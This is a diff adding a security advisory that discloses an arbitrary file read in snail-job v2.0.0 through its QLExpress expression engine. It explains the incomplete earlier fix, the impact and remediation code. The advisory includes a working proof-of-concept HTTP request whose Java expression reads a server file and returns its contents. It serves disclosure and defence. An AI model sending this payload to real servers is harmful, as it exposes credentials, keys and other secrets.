@@ -1,0 +1,140 @@
+#  snail-job QLExpress Expression Engine Security Misconfiguration Leading to Arbitrary File Read
+
+## Description
+
+snail-job (Distributed Task Scheduling & Retry Platform) v2.0.0 is vulnerable to **arbitrary file disclosure** via the `/snail-job/workflow/check-node-expression` endpoint. The QLExpress engine (type=3) executes user-supplied Java expressions without adequate security restrictions.
+
+The root cause is in `QLExpressEngine.java`: the fix for **CVE-2025-14674** (QLExpress code injection) only added `addSecurityRiskMethod(InitialContext.class, "doLookup")` to block JNDI injection, leaving `java.io.File`, `java.io.FileOutputStream`, `java.nio.file.Files`, `java.lang.System`, `java.net.InetAddress` and other critical classes completely unrestricted.
+
+An authenticated attacker with `USER` role can craft a QLExpress expression to read arbitrary files from the server, including configuration files containing database credentials, secrets, and other sensitive data.
+
+## Affected Version
+
+- snail-job **v2.0.0**
+
+## Affected Component
+
+- `snail-job-common/.../expression/strategy/QLExpressEngine.java` (lines 24-38)
+- Endpoint: `POST /snail-job/workflow/check-node-expression`
+
+## Attack Vector
+
+**Remote**, requires low-privileged authentication (`@LoginRequired(role = RoleEnum.USER)`).
+
+## Proof of Concept (PoC)
+
+The following request reads `C:\Windows\win.ini` from a Windows server:
+
+```
+POST /snail-job/workflow/check-node-expression HTTP/1.1
+Host: target:8080
+Content-Type: application/json
+SNAIL-JOB-AUTH: <valid-jwt-token>
+SNAIL-JOB-NAMESPACE-ID: <valid-namespace-id>
+
+{
+  "expressionType": 3,
+  "nodeExpression": "new java.util.Scanner(new java.io.File(\"C:/Windows/win.ini\")).useDelimiter(\"\\\\Z\").next();",
+  "checkContent": "{}"
+}
+```
+
+**Expected response** (file content exfiltrated in `data.value`):
+
+```json
+{
+  "status": 1,
+  "data": {
+    "key": 1,
+    "value": "; for 16-bit app support\r\n[fonts]\r\n[extensions]\r\n..."
+  }
+}
+```
+
+The same technique can be used to read `application.yml` (containing database credentials), SSH keys, source code, or any other file the JVM process has read access to.
+
+## Root Cause
+
+`QLExpressEngine.java:24-38`:
+
+```java
+public class QLExpressEngine extends AbstractExpressionEngine {
+    private static final ExpressRunner ENGINE = new ExpressRunner();
+
+    static {
+        // fix => https://gitee.com/aizuda/snail-job/issues/ICNUG0
+        QLExpressRunStrategy.addSecurityRiskMethod(InitialContext.class, "doLookup");
+    }
+
+    @Override
+    public Object doEval(String expression, Map<String, Object> context) {
+        // ...
+        return ENGINE.execute(expression, defaultContext, null, true, false);
+    }
+}
+```
+
+The security fix for CVE-2025-14674 blocks `InitialContext.doLookup` (JNDI) but does **not** call `setForbiddenInvokeSecurityRiskMethods(true)`, and fails to restrict file I/O classes (`File`, `FileOutputStream`, `Files`), `System.load/loadLibrary`, or `InetAddress`.
+
+## Impact
+
+An attacker with a valid low-privilege user account can read arbitrary files from the snail-job server, including:
+
+- Database credentials from `application.yml`
+- JWT signing secrets
+- SSH private keys
+- Source code and business logic
+- Any other file readable by the JVM process
+
+**CVSS v3.1 Score: 7.7 HIGH** (AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N)
+
+*Note: The root cause is an insecure expression engine configuration that could also enable file write, DLL loading, and SSRF attacks, but this advisory focuses on the verified arbitrary file read.*
+
+## Remediation
+
+### Immediate
+
+Disable Aviator and QLExpress engines in `ExpressionTypeEnum.java`, keeping only the safe SpEL engine:
+
+```java
+SPEL(1, new SpELExpressionEngine()),
+// AVIATOR(2, new AviatorExpressionEngine()),  // REMOVE
+// QL(3, new QLExpressEngine()),                // REMOVE
+```
+
+### Proper Fix (if QLExpress must be retained)
+
+```java
+static {
+    QLExpressRunStrategy.setForbiddenInvokeSecurityRiskMethods(true);
+    QLExpressRunStrategy.addSecurityRiskMethod(InitialContext.class, "doLookup");
+    QLExpressRunStrategy.addSecurityRiskMethod(FileOutputStream.class, "<init>");
+    QLExpressRunStrategy.addSecurityRiskMethod(File.class, "<init>");
+    QLExpressRunStrategy.addSecurityRiskMethod(System.class, "load");
+    QLExpressRunStrategy.addSecurityRiskMethod(System.class, "loadLibrary");
+    QLExpressRunStrategy.addSecurityRiskMethod(InetAddress.class, "getByName");
+    QLExpressRunStrategy.addSecurityRiskMethod(Class.class, "forName");
+}
+```
+
+## Relationship with Existing CVEs
+
+| CVE            | Relation                                                     |
+| -------------- | ------------------------------------------------------------ |
+| CVE-2025-14674 | Fix was incomplete — only blocked JNDI, left file I/O unrestricted |
+| CVE-2025-2622  | Deserialization, unrelated                                   |
+| CVE-2025-15246 | macOS Fury deserialization, unrelated                        |
+
+## Timeline
+
+- **2026-06-11**: Vulnerability discovered and verified
+- **2026-06-11**: CVE ID requested
+
+## Credit
+
+- Discoverer: zyh
+
+## References
+
+- [CVE-2025-14674: snail-job QLExpress Code Injection](https://app.opencve.io/cve/CVE-2025-14674/)
+- [snail-job GitHub](https://github.com/aizuda/snail-job)
